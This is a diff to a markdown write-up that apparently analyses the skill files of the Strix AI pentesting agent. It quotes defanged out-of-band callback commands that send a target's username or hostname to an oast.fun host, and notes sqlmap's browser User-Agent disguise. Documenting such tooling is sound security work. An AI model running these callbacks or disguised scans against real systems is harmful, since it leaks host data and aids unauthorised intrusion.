@@ -894,7 +894,7 @@ with the Caido proxy listening on port 48080 inside it
   ([naabu.md:35](https://github.com/usestrix/strix/blob/6fd105fb8ed968a7c9f1a9e850c720f64f6e8053/strix/skills/tooling/naabu.md#L35))
   and `subfinder -all -recursive -rl 20`
   ([subfinder.md:35](https://github.com/usestrix/strix/blob/6fd105fb8ed968a7c9f1a9e850c720f64f6e8053/strix/skills/tooling/subfinder.md#L35)).
-  The `sqlmap` line above makes sqlmap send a browser User-Agent rather than its own.
+  `sqlmap --random-agent` sends a browser User-Agent rather than its own.
 - Out-of-band callbacks: the skills tell the agent to use `interactsh-client` for a random name
   under `oast[.]fun`, with examples that put the target's user or host name in the label
   (`nslookup $(whoami).xyz.oast[.]fun`, `curl https://xyz.oast[.]fun/$(hostname)`)
